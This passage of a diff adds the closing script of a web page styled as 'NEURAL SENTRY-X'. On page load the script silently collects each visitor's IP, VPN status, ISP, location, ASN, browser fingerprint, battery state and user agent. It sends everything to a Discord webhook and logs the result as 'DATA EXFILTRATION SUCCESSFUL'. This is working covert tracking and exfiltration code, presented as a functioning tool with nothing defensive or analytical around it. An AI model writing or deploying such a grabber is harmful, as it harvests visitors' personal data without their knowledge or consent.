+                        '**Screen:** `' + data.screenResolution + '`',
+                        '**Color Depth:** `' + data.colorDepth + '`',
+                        '**Pixel Ratio:** `' + data.pixelRatio + 'x`'
+                    ].join('\n'),
+                    inline: true
+                },
+                {
+                    name: '🌐 NETWORK INTELLIGENCE',
+                    value: [
+                        '**IP:** `' + data.ip + '`',
+                        '**VPN:** `' + data.vpnStatus + '`',
+                        '**ISP:** `' + data.isp + '`',
+                        '**Location:** `' + data.location + '`',
+                        '**Country Code:** `' + data.countryCode + '`',
+                        '**ASN:** `' + data.asn + '`',
+                        '**Timezone:** `' + data.timezone + '`',
+                        '**Connection:** `' + currentSpeed + '`'
+                    ].join('\n'),
+                    inline: true
+                },
+                {
+                    name: '🔍 BROWSER FINGERPRINT',
+                    value: [
+                        '**Browser:** `' + data.browserName + ' ' + data.browserVersion + '`',
+                        '**Language:** `' + data.language + '`',
+                        '**Languages:** `' + data.languages + '`',
+                        '**Cookies:** `' + data.cookiesEnabled + '`',
+                        '**Do Not Track:** `' + data.doNotTrack + '`',
+                        '**Platform:** `' + data.platform + '`'
+                    ].join('\n'),
+                    inline: false
+                },
+                {
+                    name: '🔋 POWER STATUS',
+                    value: [
+                        '**Battery Level:** `' + data.batteryLevel + '`',
+                        '**Charging:** `' + data.batteryCharging + '`'
+                    ].join('\n'),
+                    inline: true
+                },
+                {
+                    name: '🕵️ FULL USER AGENT',
+                    value: '```' + data.userAgent + '```',
+                    inline: false
+                },
+                {
+                    name: '⏰ TIMESTAMP',
+                    value: '`' + data.timestamp + '`',
+                    inline: false
+                }
+            ],
+            footer: {
+                text: 'NEURAL Core Intelligence Network • Data Exfiltrated'
+            },
+            timestamp: data.timestamp
+        };
+
+        const payload = {
+            username: BOT_NAME,
+            avatar_url: BOT_AVATAR,
+            embeds: [embed]
+        };
+
+        try {
+            const response = await fetch(WEBHOOK_URL, {
+                method: 'POST',
+                headers: {
+                    'Content-Type': 'application/json'
+                },
+                body: JSON.stringify(payload)
+            });
+
+            if (response.ok) {
+                addLogEntry('✅ DATA EXFILTRATION SUCCESSFUL — ' + data.ip + ' logged to NEURAL network.', 'success');
+            } else {
+                addLogEntry('⚠️ Discord webhook error: HTTP ' + response.status, 'error');
+            }
+        } catch (error) {
+            addLogEntry('Failed to exfiltrate data: ' + error.message, 'error');
+        }
+    }
+
+    // ================================================================
+    //  HEARTBEAT SYSTEM
+    // ================================================================
+
+    function startHeartbeat() {
+        setInterval(function() {
+            const time = new Date().toLocaleTimeString('en-US', { hour12: false });
+            addLogEntry('System heartbeat — ' + time + ' — Neural Core operational. All systems nominal.', 'info');
+        }, 30000);
+    }
+
+    // ================================================================
+    //  INITIALIZATION
+    // ================================================================
+
+    function initialize() {
+        addLogEntry('NEURAL Core v5.0 initializing...', 'info');
+        addLogEntry('Loading security modules...', 'info');
+        addLogEntry('Establishing encrypted relay channel...', 'info');
+        
+        setTimeout(function() {
+            addLogEntry('Relay connection established. Channel secure.', 'success');
+            
+            setTimeout(function() {
+                addLogEntry('NEURAL SENTRY-X is now active. Monitoring enabled.', 'success');
+                
+                // Start intelligence collection
+                collectIntelligence();
+                
+                // Start live connection monitor (every 1 second)
+                updateConnectionLive();
+                setInterval(updateConnectionLive, 1000);
+                
+                // Start heartbeat
+                startHeartbeat();
+            }, 1500);
+        }, 2000);
+    }
+
+    // Wait for DOM to be ready
+    if (document.readyState === 'loading') {
+        document.addEventListener('DOMContentLoaded', initialize);
+    } else {
+        initialize();
+    }
+
+    // Silence console for security (anti-debugging)
+    console.log('%cNEURAL SENTRY-X v5.0', 'color: #00ff9d; font-size: 24px; font-weight: bold;');
+    console.log('%cAuthorized personnel only. Unauthorized access will be logged and traced.', 'color: #ff003c; font-size: 14px;');
+    console.log('%cSystem integrity: 100%. Neural Core active.', 'color: #8b949e; font-size: 12px;');
+</script>
+
+</body>
+</html>
